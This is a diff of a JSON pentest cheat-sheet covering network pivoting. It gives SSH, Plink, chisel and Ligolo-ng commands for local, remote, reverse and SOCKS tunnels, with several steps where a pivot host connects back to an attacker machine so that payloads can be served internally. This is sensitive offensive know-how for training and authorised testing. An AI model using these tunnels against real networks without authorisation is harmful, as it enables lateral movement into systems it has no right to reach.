+        "next": "enable it only after you have rollback commands ready.",
+        "mistake": "assuming forwarding is on because the pivot has two NICs — the kernel default is off.",
+        "evidence": "the `sysctl` or registry value."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "tunneling-ssh-tunneling",
+     "title": "SSH Tunneling",
+     "rawTitle": "3. SSH Tunneling",
      "blocks": [
       {
        "type": "step",
        "id": "tunneling-01",
-       "n": "01",
+       "n": "07",
        "title": "Local port forward (ssh -L)",
        "priority": "Core",
        "priorityRaw": "Core",
@@ -13478,16 +14263,18 @@
        "commands": [
         {
          "lang": "bash",
-         "code": "ssh -L <LOCAL_PORT>:127.0.0.1:<REMOTE_PORT> <USERNAME>@<TARGET_IP>\n# example: reach the pivot's local MySQL on Kali:3306\nssh -L 3306:127.0.0.1:3306 <USERNAME>@<TARGET_IP>"
+         "code": "ssh -N -L <LOCAL_PORT>:<INTERNAL_IP>:<TARGET_PORT> <USERNAME>@<PIVOT_IP>\n# example: pivot's own local service on Kali:<LOCAL_PORT>\nssh -N -L <LOCAL_PORT>:127.0.0.1:<TARGET_PORT> <USERNAME>@<PIVOT_IP>\n# verify from another Kali terminal\nss -tlnp | grep <LOCAL_PORT>\ncurl -v http://127.0.0.1:<LOCAL_PORT>/\n# cleanup: close the SSH session (Ctrl-C), or kill the PID shown by ss"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "a normal SSH session; while it stays open, `127.0.0.1:<LOCAL_PORT>` on Kali reaches `<REMOTE_PORT>` **as seen from the pivot**.",
-        "decision": "the service is on another internal host → point the middle at that host: `ssh -L <LOCAL_PORT>:<INTERNAL_IP>:<REMOTE_PORT> <USERNAME>@<TARGET_IP>`.",
+        "purpose": "Expose one internal TCP service on Kali through an SSH connection to the pivot.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags. **Initiator:** Kali connects to `<PIVOT_IP>:22`. The forwarded port appears on **Kali** `127.0.0.1:<LOCAL_PORT>`.",
+        "lookFor": "a normal SSH session; while it stays open, Kali's local port reaches the service **as seen from the pivot**.",
+        "decision": "the service is on another internal host → point the middle at `<INTERNAL_IP>`.",
         "next": "connect to `127.0.0.1:<LOCAL_PORT>` on Kali.",
-        "mistake": "assuming the forward reaches Kali's network. The right-hand side is resolved **from the pivot**, not from Kali.",
-        "evidence": "the SSH session plus a successful connection to the forwarded port."
+        "mistake": "assuming the forward reaches Kali's network. The right-hand side is resolved from the pivot, not Kali.",
+        "evidence": "the SSH command plus a successful connection to the forwarded port."
        },
        "notes": "",
        "tables": [],
@@ -13499,7 +14286,7 @@
       {
        "type": "step",
        "id": "tunneling-02",
-       "n": "02",
+       "n": "08",
        "title": "Remote port forward (ssh -R)",
        "priority": "Core",
        "priorityRaw": "Core",
@@ -13509,16 +14296,18 @@
        "commands": [
         {
          "lang": "bash",
-         "code": "ssh -R <REMOTE_PORT>:127.0.0.1:<LOCAL_PORT> <USERNAME>@<TARGET_IP>\n# example: make Kali's HTTP server reachable on the target network\nssh -R 8080:127.0.0.1:8000 <USERNAME>@<TARGET_IP>"
+         "code": "ssh -N -R <REMOTE_PORT>:127.0.0.1:<LOCAL_PORT> <USERNAME>@<PIVOT_IP>\n# if the SSH server permits GatewayPorts, bind on all addresses on the pivot\nssh -N -R 0.0.0.0:<REMOTE_PORT>:127.0.0.1:<LOCAL_PORT> <USERNAME>@<PIVOT_IP>\n# verify from the pivot\ncurl -v http://127.0.0.1:<REMOTE_PORT>/\n# cleanup: close the SSH session"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "traffic to `<TARGET_IP>:<REMOTE_PORT>` arriving at Kali's `127.0.0.1:<LOCAL_PORT>`.",
-        "decision": "internal hosts must reach your payload server → this is the pattern (serve from Kali, forward onto the pivot).",
-        "next": "start the Kali service first, then open the tunnel.",
-        "mistake": "`GatewayPorts no` (the default) binds the remote listener to `127.0.0.1` on the pivot — only the pivot itself can use it. Add `-R 0.0.0.0:<REMOTE_PORT>:…` only if the server allows it.",
-        "evidence": "a `curl` from the pivot to `127.0.0.1:<REMOTE_PORT>`."
+        "purpose": "Expose a Kali service on the pivot so internal hosts can reach back to you.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags. **Initiator:** Kali connects outbound to the pivot. The forwarded port appears on the **pivot**.",
+        "lookFor": "traffic to `<PIVOT_IP>:<REMOTE_PORT>` arriving at Kali's `127.0.0.1:<LOCAL_PORT>`.",
+        "decision": "internal hosts must reach your payload server → this is the pattern; start the Kali service first.",
+        "next": "serve the payload, then open the tunnel.",
+        "mistake": "`GatewayPorts no` (the default) binds the remote listener to `127.0.0.1` on the pivot — only the pivot itself can use it.",
+        "evidence": "a `curl` from the pivot to the remote port."
        },
        "notes": "",
        "tables": [],
@@ -13530,7 +14319,7 @@
       {
        "type": "step",
        "id": "tunneling-03",
-       "n": "03",
+       "n": "09",
        "title": "Dynamic SOCKS (ssh -D)",
        "priority": "Core",
        "priorityRaw": "Core",
@@ -13540,16 +14329,18 @@
        "commands": [
         {
          "lang": "bash",
-         "code": "ssh -D 1080 -N -f <USERNAME>@<TARGET_IP>"
+         "code": "ssh -D <SOCKS_PORT> -N -f <USERNAME>@<PIVOT_IP>\nss -tlnp | grep <SOCKS_PORT>\ncurl --socks5 127.0.0.1:<SOCKS_PORT> -s -o /dev/null -w \"%{http_code}\\n\" http://<INTERNAL_IP>/\n# cleanup\nfuser -k <SOCKS_PORT>/tcp"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "a SOCKS proxy on `127.0.0.1:1080` that exits at the pivot.",
-        "decision": "more than one port or host to reach → SOCKS. One port → `ssh -L` is simpler.",
-        "next": "Step 04 (proxychains).",
+        "purpose": "Create a SOCKS proxy on Kali that exits through the pivot for many TCP hosts.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags. **Initiator:** Kali; the SOCKS listener is on **Kali** `127.0.0.1:<SOCKS_PORT>` and traffic exits at the pivot.",
+        "lookFor": "a listening socket on `<SOCKS_PORT>` and a real HTTP status code through it.",
+        "decision": "more than one port or host → SOCKS. One port → `ssh -L` is simpler.",
+        "next": "Step 58 (proxychains).",
         "mistake": "forgetting `-N -f`: without them you get an interactive shell and no background proxy.",
-        "evidence": "`ss -tlnp | grep 1080` on Kali."
+        "evidence": "the `ss` output and a successful proxied request."
        },
        "notes": "",
        "tables": [],
@@ -13560,9 +14351,108 @@
       },
       {
        "type": "step",
-       "id": "tunneling-04",
-       "n": "04",
-       "title": "Proxychains",
+       "id": "tunneling-18",
+       "n": "10",
+       "title": "Reverse SSH tunnel from a pivot that cannot accept inbound",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "pivot",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# on the Linux pivot — connects outward to Kali\nssh -N -R <REMOTE_PORT>:<INTERNAL_IP>:<TARGET_PORT> <USERNAME>@<ATTACKER_IP>\n# on Kali — verify the listener and the service\nss -tlnp | grep <REMOTE_PORT>\ncurl -v http://127.0.0.1:<REMOTE_PORT>/\n# cleanup: close the session on the pivot"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Reverse a port forward when the pivot cannot accept inbound SSH but can dial Kali.",
+        "prereqs": "an SSH server must run on Kali (`sudo systemctl start ssh`) with `GatewayPorts clientspecified` if other internal hosts need the listener. No live tunnel was run for this note. **Initiator:** the pivot connects to `<ATTACKER_IP>:22`; the port appears on **Kali** `127.0.0.1:<REMOTE_PORT>`.",
+        "lookFor": "a listener on Kali and a response from the internal service.",
+        "decision": "inbound firewall blocks SSH to the pivot → reverse is the only SSH option.",
+        "next": "enumerate the service directly from Kali.",
+        "mistake": "expecting the listener to be reachable from other internal hosts without `GatewayPorts`.",
+        "evidence": "the pivot's SSH command and the Kali-side response."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-10",
+       "n": "11",
+       "title": "SSH through an intermediate host",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# one-off command through a jump host\nssh -J <USERNAME>@<PIVOT_IP> <USERNAME>@<INTERNAL_IP> 'hostname; ip -br addr'\n# SOCKS that exits at the far host\nssh -D <SOCKS_PORT> -N -f -J <USERNAME>@<PIVOT_IP> <USERNAME>@<INTERNAL_IP>\n# verify from Kali\ncurl --socks5 127.0.0.1:<SOCKS_PORT> -s -o /dev/null -w \"%{http_code}\\n\" http://<INTERNAL_IP>/\n# cleanup\nfuser -k <SOCKS_PORT>/tcp"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Reach a second host through a jump pivot when one hop cannot reach the target.",
+        "prereqs": "key-based auth on both hops and `AllowTcpForwarding yes` on the intermediate host. This chain was not executed for this note. **Initiator:** Kali opens two SSH connections; the SOCKS listener is on **Kali** and exits at the second host.",
+        "lookFor": "the `hostname` output belonging to the far host, not the jump host.",
+        "decision": "add a hop only when the first pivot genuinely cannot reach the target.",
+        "next": "re-run proxychains tools against the new exit.",
+        "mistake": "stacking proxychains on proxychains — one SOCKS entry that exits deep enough is cleaner.",
+        "evidence": "the jump command and the far host's output."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-19",
+       "n": "12",
+       "title": "Background and resilient SSH tunnels",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ssh -N -f -L <LOCAL_PORT>:<INTERNAL_IP>:<TARGET_PORT> <USERNAME>@<PIVOT_IP>\nssh -N -f -D <SOCKS_PORT> <USERNAME>@<PIVOT_IP>\nautossh -M 0 -f -N -D <SOCKS_PORT> <USERNAME>@<PIVOT_IP>\n# verify\nss -tlnp | grep -E '<LOCAL_PORT>|<SOCKS_PORT>'\n# cleanup\nfuser -k <LOCAL_PORT>/tcp <SOCKS_PORT>/tcp"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Detach SSH tunnels so they survive the starting shell and keep working.",
+        "prereqs": "`autossh` may need `sudo apt install autossh`; it is not installed on every build host. This step was not executed for this note. **Initiator:** Kali; listeners stay on **Kali**.",
+        "lookFor": "the sockets remaining after the parent shell exits.",
+        "decision": "long exam enumeration → `autossh`; a short single check → `-f` is enough.",
+        "next": "use the listener with your tool.",
+        "mistake": "backgrounding with `&` but leaving the session tied to a terminal that closes.",
+        "evidence": "the listening sockets."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-11",
+       "n": "13",
+       "title": "Verify and clean up SSH tunnels",
        "priority": "Core",
        "priorityRaw": "Core",
        "runOn": "kali",
@@ -13571,16 +14461,55 @@
        "commands": [
         {
          "lang": "bash",
-         "code": "echo 'socks5 127.0.0.1 1080' | sudo tee -a /etc/proxychains4.conf\nproxychains4 nmap -Pn -sT -p 445,3389 <INTERNAL_IP>\nproxychains4 nxc smb <INTERNAL_IP> -u <USERNAME> -p <PASSWORD>"
+         "code": "ss -tlnp | grep -E '<LOCAL_PORT>|<REMOTE_PORT>|<SOCKS_PORT>'\ncurl -v http://127.0.0.1:<LOCAL_PORT>/\ncurl --socks5 127.0.0.1:<SOCKS_PORT> -s -o /dev/null -w \"%{http_code}\\n\" http://<INTERNAL_IP>/\n# cleanup by port\nfuser -k <LOCAL_PORT>/tcp\nfuser -k <SOCKS_PORT>/tcp"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "the tool's output arriving through the proxy, and `|S-chain|-<>-` lines when `-q` is not set.",
-        "decision": "DNS fails inside the proxy → enable `proxy_dns` in the config, or use IP addresses only.",
-        "next": "run the actual enumeration tool through it.",
-        "mistake": "using a SYN scan (`-sS`) through proxychains. A SOCKS proxy carries **TCP connect** only — use `-sT`, and `-Pn` because ICMP is not proxied.",
-        "evidence": "the proxychains command and its successful output."
+        "purpose": "Prove an SSH tunnel really reaches the target and remove its listener afterwards.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "a listener AND a real response — a listening socket alone does not prove the pivot can reach the target.",
+        "decision": "listener present but request times out → test connectivity **from the pivot** before blaming the tunnel.",
+        "next": "if the pivot cannot reach the target, choose Ligolo-ng or a new pivot.",
+        "mistake": "declaring success because `ss` shows a port.",
+        "evidence": "both the socket listing and the successful request."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-20",
+       "n": "14",
+       "title": "Plink from a Windows host",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "cmd",
+         "code": ":: local forward from Windows to an internal service through the pivot\nplink.exe -ssh -N -L <LOCAL_PORT>:<INTERNAL_IP>:<TARGET_PORT> <USERNAME>@<PIVOT_IP> -pw <PASSWORD>\n:: reverse forward back to Kali\nplink.exe -ssh -N -R <REMOTE_PORT>:127.0.0.1:<LOCAL_PORT> <USERNAME>@<ATTACKER_IP> -pw <PASSWORD>\n:: verify on Windows\nnetstat -ano | findstr <LOCAL_PORT>"
+        },
+        {
+         "lang": "powershell",
+         "code": "Test-NetConnection -ComputerName 127.0.0.1 -Port <LOCAL_PORT>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Use Plink as a Windows SSH client to create local or remote forwards without OpenSSH.",
+        "prereqs": "`plink.exe` from PuTTY must be present; first connection asks for host-key confirmation or use `-batch -hostkey`. This was not run for this note. **Initiator:** the Windows host connects to the SSH server; the local listener is on **Windows**, the reverse listener on **Kali**.",
+        "lookFor": "`netstat` showing the forwarded port.",
+        "decision": "no Windows SSH client but Plink is allowed → native alternative to installing OpenSSH.",
+        "next": "connect with your Windows tool.",
+        "mistake": "using `-L` when you need the pivot to reach back into Windows — that is `-R`.",
+        "evidence": "the Plink command and the netstat entry."
        },
        "notes": "",
        "tables": [],
@@ -13593,14 +14522,14 @@
      "tables": []
     },
     {
-     "id": "tunneling-chisel-no-ssh-required",
-     "title": "Chisel (no SSH required)",
-     "rawTitle": "B. Chisel (no SSH required)",
+     "id": "tunneling-chisel",
+     "title": "Chisel",
+     "rawTitle": "4. Chisel",
      "blocks": [
       {
        "type": "step",
        "id": "tunneling-05",
-       "n": "05",
+       "n": "15",
        "title": "Start the chisel server",
        "priority": "Core",
        "priorityRaw": "Core",
@@ -13610,15 +14539,17 @@
        "commands": [
         {
          "lang": "bash",
-         "code": "chisel server -p <LOCAL_PORT> --reverse --socks5"
+         "code": "chisel server -p <LOCAL_PORT> --reverse --socks5\n# verify\nss -tlnp | grep <LOCAL_PORT>\n# cleanup: Ctrl-C"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "`server: Listening on https://0.0.0.0:<LOCAL_PORT>`.",
+        "purpose": "Start the Kali-side chisel server that accepts reverse clients and SOCKS tunnels.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags. **Initiator:** Kali listens; clients connect back to it.",
+        "lookFor": "`server: Listening on 0.0.0.0:<LOCAL_PORT>`.",
         "decision": "the pivot can reach Kali outbound → this is the most reliable pivot when SSH is closed.",
-        "next": "Step 06.",
-        "mistake": "running the server without `--reverse` and then trying an `R:` client connection — reverse tunnels are rejected.",
+        "next": "Step 16.",
+        "mistake": "running the server without `--reverse` then trying an `R:` client connection — reverse tunnels are rejected.",
         "evidence": "the server log showing a client connection."
        },
        "notes": "",
@@ -13631,26 +14562,226 @@
       {
        "type": "step",
        "id": "tunneling-06",
-       "n": "06",
+       "n": "16",
        "title": "chisel client (reverse SOCKS)",
        "priority": "Core",
        "priorityRaw": "Core",
-       "runOn": "either",
+       "runOn": "pivot",
        "status": "Syntax Checked",
        "statusRaw": "Syntax Checked",
        "commands": [
         {
          "lang": "bash",
-         "code": "# upload chisel to the pivot first, then\nchisel client <ATTACKER_IP>:<LOCAL_PORT> R:socks"
+         "code": "# upload the binary to the pivot first\nchisel client <ATTACKER_IP>:<LOCAL_PORT> R:socks\n# verify on Kali\nss -tlnp | grep 1080\ncurl --socks5 127.0.0.1:1080 -s -o /dev/null -w \"%{http_code}\\n\" http://<INTERNAL_IP>/\n# cleanup: stop client, then server"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "`client: Connected` and a SOCKS proxy on Kali at `127.0.0.1:1080`.",
-        "decision": "need a single port instead of SOCKS → `chisel client <ATTACKER_IP>:<LOCAL_PORT> R:<REMOTE_PORT>:127.0.0.1:<SERVICE_PORT>`.",
-        "next": "point proxychains at 1080 (Step 04).",
-        "mistake": "assuming the SOCKS port is configurable on the client in `R:socks` form — chisel uses 1080 by default; specify `R:1081:socks` to change it.",
-        "evidence": "the client log and a proxied request."
+        "purpose": "Connect the pivot back to chisel and create a SOCKS proxy on Kali.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags. **Initiator:** the pivot connects to Kali; the SOCKS proxy appears on **Kali** `127.0.0.1:1080`.",
+        "lookFor": "`client: Connected` and a working proxied request.",
+        "decision": "need a single port instead of SOCKS → Step 18.",
+        "next": "Step 58 for proxychains.",
+        "mistake": "assuming the SOCKS port is configurable in `R:socks` form — use `R:<SOCKS_PORT>:socks` to change it.",
+        "evidence": "the client log and the proxied request."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-21",
+       "n": "17",
+       "title": "Local port forwarding with chisel",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# on the pivot: normal (non-reverse) server\nchisel server -p <REMOTE_PORT>\n# on Kali: expose <INTERNAL_IP>:<TARGET_PORT> as 127.0.0.1:<LOCAL_PORT>\nchisel client <PIVOT_IP>:<REMOTE_PORT> <LOCAL_PORT>:<INTERNAL_IP>:<TARGET_PORT>\n# verify on Kali\ncurl -v http://127.0.0.1:<LOCAL_PORT>/\n# cleanup: stop client, then server"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Expose an internal TCP service on Kali when the pivot can accept a chisel connection.",
+        "prereqs": "the pivot must be able to listen on `<REMOTE_PORT>` and Kali must reach it. This setup was not executed for this note. **Initiator:** Kali connects to the pivot; the listener is on **Kali**.",
+        "lookFor": "`client: Connected` and a response from the internal service.",
+        "decision": "inbound to the pivot is allowed → this avoids exposing a reverse listener on Kali.",
+        "next": "enumerate the forwarded port.",
+        "mistake": "starting the pivot server with `--reverse` for a forward connection.",
+        "evidence": "both logs and the successful request."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-22",
+       "n": "18",
+       "title": "Remote port forwarding with chisel",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "pivot",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# on Kali\nchisel server -p <LOCAL_PORT> --reverse\n# on the pivot: expose a service reachable from the pivot on Kali:<REMOTE_PORT>\nchisel client <ATTACKER_IP>:<LOCAL_PORT> R:<REMOTE_PORT>:127.0.0.1:<TARGET_PORT>\n# verify on Kali\ncurl -v http://127.0.0.1:<REMOTE_PORT>/\n# cleanup: stop client, then server"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Expose a Kali-side service through a reverse chisel tunnel from the pivot.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags. **Initiator:** the pivot; the listener appears on **Kali** `<REMOTE_PORT>`.",
+        "lookFor": "a local listener on Kali and a response from the pivot-side service.",
+        "decision": "internal hosts must reach a Kali service → reverse forward is the right shape.",
+        "next": "serve the payload from Kali.",
+        "mistake": "pointing the `R:` target at `<INTERNAL_IP>` when the service is on the pivot itself.",
+        "evidence": "the client log and the Kali-side response."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-23",
+       "n": "19",
+       "title": "Multiple ports in one chisel tunnel",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# on the pivot\nchisel server -p <REMOTE_PORT>\n# on Kali: two forwards in a single client\nchisel client <PIVOT_IP>:<REMOTE_PORT> <LOCAL_PORT>:<INTERNAL_IP>:<TARGET_PORT> <HTTP_PORT>:<INTERNAL_IP>:80\nss -tlnp | grep -E '<LOCAL_PORT>|<HTTP_PORT>'\n# cleanup: stop client, then server"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Carry several distinct TCP ports in a single chisel client session.",
+        "prereqs": "several distinct ports must be free on Kali; the second one is tracked by `<HTTP_PORT>`. Not executed for this note. **Initiator:** Kali; both listeners are on **Kali**.",
+        "lookFor": "two listening sockets and two successful requests.",
+        "decision": "two or three ports → multiple forwards; more than that → SOCKS.",
+        "next": "use each local port directly.",
+        "mistake": "reusing the same local port for both mappings.",
+        "evidence": "the `ss` listing with both ports."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-24",
+       "n": "20",
+       "title": "Authenticated chisel tunnel",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# on Kali\nchisel server -p <LOCAL_PORT> --reverse --auth <USERNAME>:<PASSWORD>\n# on the pivot\nchisel client --auth <USERNAME>:<PASSWORD> <ATTACKER_IP>:<LOCAL_PORT> R:socks\nss -tlnp | grep 1080\n# cleanup: stop client, then server"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Require matching credentials so an unrelated host cannot attach to the chisel tunnel.",
+        "prereqs": "both ends need the same credentials; `<PASSWORD>` is a sensitive field and is never persisted. Not executed for this note.",
+        "lookFor": "a successful client connection; unauthenticated peers are rejected.",
+        "decision": "shared or noisy network → authenticate so another host cannot attach to your proxy.",
+        "next": "point proxychains at the SOCKS port.",
+        "mistake": "putting credentials in the server command and not the client (or vice versa).",
+        "evidence": "both command lines with the password redacted in your notes."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-25",
+       "n": "21",
+       "title": "Background chisel execution",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# on Kali: detached server\nnohup chisel server -p <LOCAL_PORT> --reverse --socks5 > /tmp/chisel-server.log 2>&1 &\n# on the pivot: detached client\nnohup chisel client <ATTACKER_IP>:<LOCAL_PORT> R:socks > /tmp/chisel-client.log 2>&1 &\n# verify\nss -tlnp | grep 1080\ntail -n 20 /tmp/chisel-client.log\n# cleanup by PID reported by ss / ps\nkill 12345"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Detach chisel with logging so long-running enumeration survives shell exit.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "the listener surviving shell exit and a log with `Connected`.",
+        "decision": "long-running enumeration → detach; a quick check → foreground is easier to stop.",
+        "next": "run tools through the proxy.",
+        "mistake": "losing the process because the SSH session that started it closed.",
+        "evidence": "the log and the listening socket."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-26",
+       "n": "22",
+       "title": "Chisel troubleshooting and cleanup",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ss -tlnp | grep -E '<LOCAL_PORT>|1080'\ncurl --socks5 127.0.0.1:1080 -s -o /dev/null -w \"%{http_code}\\n\" http://<INTERNAL_IP>/\n# cleanup\nfuser -k 1080/tcp\nfuser -k <LOCAL_PORT>/tcp"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Check both chisel logs and listeners, then stop the proxy cleanly.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "a socket on the expected side and a real HTTP response.",
+        "decision": "`R:` rejected → restart server with `--reverse`. Proxy connects but times out → test reachability from the pivot itself.",
+        "next": "re-establish with corrected flags.",
+        "mistake": "checking only the client log; the server log tells you why a reverse tunnel was refused.",
+        "evidence": "both logs and the verification request."
        },
        "notes": "",
        "tables": [],
@@ -13663,30 +14794,567 @@
      "tables": []
     },
     {
-     "id": "tunneling-without-ssh",
-     "title": "Without SSH",
-     "rawTitle": "C. Without SSH",
+     "id": "tunneling-ligolo-ng",
+     "title": "Ligolo-ng",
+     "rawTitle": "5. Ligolo-ng",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "**Ligolo-ng vs proxychains:** proxychains rewrites each tool's TCP connections one by one and does not carry UDP; it needs every tool to be proxy-aware (or LD_PRELOAD-compatible). Ligolo-ng creates a real TUN interface on Kali and installs a route, so tools run **without** a prefix and UDP works. Use SOCKS/proxychains for a couple of TCP hosts; use Ligolo-ng when you must scan a whole subnet or use tools that ignore proxy settings. **Version note:** these commands use the Ligolo-ng v0.6+ console syntax (`interface_create`, `route_add`, `tunnel_start`). Older releases used `tun` and different route commands; check `help` in your build."
+      },
+      {
+       "type": "step",
+       "id": "tunneling-27",
+       "n": "23",
+       "title": "Start the Ligolo-ng proxy on Kali",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "./proxy -l 0.0.0.0 -p <LOCAL_PORT> --autocert\nss -tlnp | grep <LOCAL_PORT>\n# cleanup: Ctrl-C in the proxy console"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Start the Ligolo-ng proxy that accepts an agent and manages the TUN route.",
+        "prereqs": "the `proxy` binary from the Ligolo-ng release must be on Kali. It was not installed or run for this note; check `./proxy -h` for your release. **Initiator:** Kali listens for the agent; nothing is forwarded yet.",
+        "lookFor": "`Listening on 0.0.0.0:<LOCAL_PORT>`.",
+        "decision": "no usable TLS certificate → `--autocert` with `-ignore-cert` on the agent is the lab-friendly option.",
+        "next": "Step 24 or 25.",
+        "mistake": "opening the TUN before an agent session exists — the console will reject it.",
+        "evidence": "the proxy listening line."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-28",
+       "n": "24",
+       "title": "Linux agent connects back to Kali",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "pivot",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "./agent -connect <ATTACKER_IP>:<LOCAL_PORT> -ignore-cert\n# back in the proxy console on Kali\nsession\n# choose the listed agent number at the prompt\n# cleanup: close the agent process on the pivot"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Connect a Linux pivot agent outward to the Ligolo-ng proxy on Kali.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags. **Initiator:** the pivot connects outward to `<ATTACKER_IP>:<LOCAL_PORT>`.",
+        "lookFor": "a session listed in the proxy console.",
+        "decision": "outbound-only pivot → this reverse agent is the correct mode.",
+        "next": "Step 26.",
+        "mistake": "connecting the agent to `<PIVOT_IP>` — the address is always the Kali proxy.",
+        "evidence": "the session entry with the pivot address."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-29",
+       "n": "25",
+       "title": "Windows agent connects back to Kali",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "cmd",
+         "code": "agent.exe -connect <ATTACKER_IP>:<LOCAL_PORT> -ignore-cert"
+        },
+        {
+         "lang": "powershell",
+         "code": "Get-Process agent -ErrorAction SilentlyContinue | Select-Object Id, ProcessName\nStop-Process -Name agent -Force"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Connect a Windows pivot agent outward when no SSH or Linux binary is available.",
+        "prereqs": "`agent.exe` must be uploaded; AV/EDR frequently flags it. No agent was run for this note. **Initiator:** the Windows pivot connects outward to Kali; the proxy console is on **Kali**.",
